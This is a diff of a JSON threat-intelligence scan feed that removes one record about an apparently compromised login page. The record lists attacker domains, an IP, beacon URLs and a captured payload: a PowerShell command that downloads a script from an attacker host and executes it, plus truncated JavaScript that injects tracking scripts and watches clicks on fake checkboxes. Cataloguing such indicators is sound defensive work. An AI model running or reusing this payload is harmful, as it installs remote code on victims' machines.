@@ -138,41 +138,5 @@
     ],
     "ReportId": "cmx6z7bhr0dnl0oml6ifg6cl5",
     "ScannedAt": "2026-12-03T03:09:12.132000+00:00"
-  },
-  {
-    "UrlDomain": "www.maruthiclient.shipcube.com",
-    "DeliveryUrl": [
-      "vendor-application.com",
-      "delivery-js-static.com",
-      "document.head.appendchild"
-    ],
-    "PayloadUrl": [
-      "https://vendor-application.com/sCneA",
-      "https://delivery-js-static.com"
-    ],
-    "IP": [
-      "68.66.229.60"
-    ],
-    "Related": [
-      {
-        "Value": "https://delivery-js-static.com/e.js?_=1796266520174",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=visit&amp;note=&amp;page=https%3a%2f%2fwww.maruthiclient.shipcube.com%2flogin&amp;ref=&amp;_=1796266522507",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=click&amp;note=&amp;page=https%3a%2f%2fwww.maruthiclient.shipcube.com%2flogin&amp;ref=&amp;_=1796266524675",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/sCneA';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
-    "ResolvedDownloadUrl": [
-      "https://vendor-application.com/sCneA",
-      "https://delivery-js-static.com"
-    ],
-    "ReportId": "cmx6ypwnr0dkc0oml6lass6cj",
-    "ScannedAt": "2026-12-03T02:55:39.751000+00:00"
   }
 ]
